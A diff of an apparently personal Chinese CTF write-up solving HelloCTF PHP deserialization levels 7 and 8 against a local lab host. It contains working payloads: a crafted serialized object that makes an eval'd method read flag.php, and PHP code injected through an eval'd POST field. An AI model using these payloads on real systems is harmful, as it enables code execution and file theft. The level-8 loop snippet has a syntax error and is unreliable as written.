@@ -39,9 +39,8 @@ print(res.text)
 
 # HelloCTF{OK_Now_y0u_c4n_se3_me}
 ```
-得到flag
----
 
+---
 ## le2
 前端提示如下:
 ```php
@@ -85,6 +84,7 @@ print(res.text)
 
 # Now Flag is HelloCTF{I_giv3_t0_y0u&y0u_giv3_t0_me}
 ```
+
 ---
 ## le3
 前端提示如下:
@@ -330,3 +330,176 @@ echo urlencode(serialize($obj));
 ?>
 ```
 然后就好了,构造的内容跟上面"private_key"的~~一模一样!!~~(呃呃,不太一样,这是url编码之后的结果)
+---
+## le7
+前端提示如下:
+```php
+<?php /* Now Your Turn */
+unserialize($_POST['o'])->backdoor();
+```
+然后他给的有示范:如下:
+```php
+<?php
+class FLAG{
+    public $flag_command = "echo 'Hello CTF!<br>';";
+
+    function backdoor(){
+        eval($this->flag_command);
+    }
+}
+$unserialize_string = 'O:4:"FLAG":1:{s:12:"flag_command";s:24:"echo 'Hello World!<br>';";}';
+$Instantiate_object = new FLAG(); // 实例化的对象
+$Unserialize_object = unserialize($unserialize_string); // 反序列化的对象
+$Instantiate_object->backdoor();
+$Unserialize_object->backdoor();
+```
+输出应该是这样的:
+'$Instantiate_object->backdoor()' will output:Hello CTF!
+'$Unserialize_object->backdoor()' will output:Hello World!  
+在这道题里,应该是让自己构造一个序列化之后的内容,然后传到这个实例中,调用这个实例中的函数,在运出来  
+先构造一个命令`highlight_file('flag.php');`,目的是把文件内容显示出来,然后序列化他,并把它传到参数o中
+```python
+import requests
+
+url = "http://php.test/Level7/index.php/"
+
+data = {
+    "o":'O:4:"FLAG":1:{s:12:"flag_command";s:27:"highlight_file(\'flag.php\');";}'
+}
+res = requests.post(url,data =data)
+
+print(res.text)
+```
+得到结果如下
+```html
+<code><span style="color: #000000">
+<br />$flag&nbsp;</span><span style="color: #007700">=&nbsp;</span><span style="color: #DD0000">"HelloCTF{1n3tanti4tion&amp;3er1alizati0n!}"</span><span style="color: #0077<br /></span><span style="color: #0000BB">?&gt;
+</span>
+</code>
+```
+`HelloCTF{1n3tanti4tion&3er1alizati0n!}`中间的amp;删掉,这是html中的东西
+---
+## le8
+下面是题目之前的提示部分,这串代码是这样的,先创建了两个全局变量(其实不用过globle声明的,globle声明用在函数(或者类的方法内部)), 然后在类的方法中调用全局参数,进行计数  
+这里面出现了两个魔术方法,一个是构造函数__construct,一个是析构函数__destruct,前者在类的实例化时候自动运行,后者在销毁时运行  
+另外,前面这个函数是可以接受参数的,在实例化的时候有这么一串代码`$demo = new FLAG('demo');`,括号里的参数就会直接到`__construct($class_name)`函数中的这个变量里
+```php
+<?php
+
+/*
+关卡 8 : 构造函数和析构函数 --- 
+*/
+
+global $destruct_flag;
+global $construct_flag;
+$destruct_flag = 0;
+$construct_flag = 0;
+
+class FLAG {
+    public $class_name;
+    public function __construct($class_name)
+    {
+        $this->class_name = $class_name;
+        global $construct_flag;
+        $construct_flag++;
+        echo "Constructor called " . $construct_flag . "<br>";
+    }
+    public function __destruct()
+    {
+        global $destruct_flag;
+        $destruct_flag++;
+        echo "Destructor called " . $destruct_flag . "<br>";
+    }
+}
+
+/*Object created*/
+$demo = new FLAG('demo'); 
+
+/*Object serialized*/
+$s = serialize($demo);
+
+/*Object unserialized*/
+$n = unserialize($s); 
+
+/*unserialized object destroyed*/
+unset($n);
+
+/*original object destroyed*/
+unset($demo);
+
+/*注意 此处为了方便演示为手动释放，一般情况下，当脚本运行完毕后，php会将未显式销毁的对象自动销毁，该行为也会调用析构函数*/
+
+/*此外 还有比较特殊的情况: PHP的GC(垃圾回收机制)会在脚本运行时自动管理内存，销毁不被引用的对象:*/
+new FLAG();
+Object created:Constructor called 1
+Object serialized: But Nothing Happen(:
+Object unserialized:But nothing happened either):
+serialized Object destroyed:Destructor called 1
+original Object destroyed:Destructor called 2
+
+This object ('new FLAG();') will be destroyed immediately because it is not assigned to any variable:Constructor called 2
+Destructor called 3
+```
+接下来就是我们的回合:
+前端提示如下:
+```php
+<?php
+
+class RELFLAG {
+
+    public function __construct()
+    {
+        global $flag;
+        $flag = 0;
+        $flag++;
+        echo "Constructor called " . $flag . "<br>";
+    }
+    public function __destruct()
+    {
+        global $flag;
+        $flag++;
+        echo "Destructor called " . $flag . "<br>";
+    }
+}
+
+function check(){
+    global $flag;
+    if($flag > 5){
+        echo "HelloCTF{???}";
+    }else{
+        echo "Check Detected flag is ". $flag;
+    }
+}
+
+if (isset($_POST['code'])) {
+    eval($_POST['code']);
+    check();
+}
+```
+这道题有多种解法,
+1. 最简单的就是利用这个判断逻辑,如果flag>5,就会返回flag,那我们从eval函数直接传一个全局变量进去,简单粗暴,一定不要在自己的代码里用eval这个函数,能钻的漏洞实在太多了
+```python
+data = {
+    "code":"$flag = 6;"
+}
+```
+2. 观察到构造函数会有重新赋值给flag,而析构函数没有,所以我们可以反序列化生成多个对象,等他们被销毁的时候就能触发`__destruct()`,从而加flag
+```python
+import requests
+
+url = "http://php.test/Level8/index.php/"
+
+code = """
+for($i=0; $i<6; $i++)
+    $obj = unserialize('O:7:"RELFLAG":0:{}');
+    unset($obj);
+}
+"""     # 括号里的东西,就是new RELFLAG()的序列化内容
+
+data = {"code": code}
+res = requests.post(url,data =data)
+
+print(res.text)
+
+# {FLAG{Construct0r_&_D3struct0r}
+```
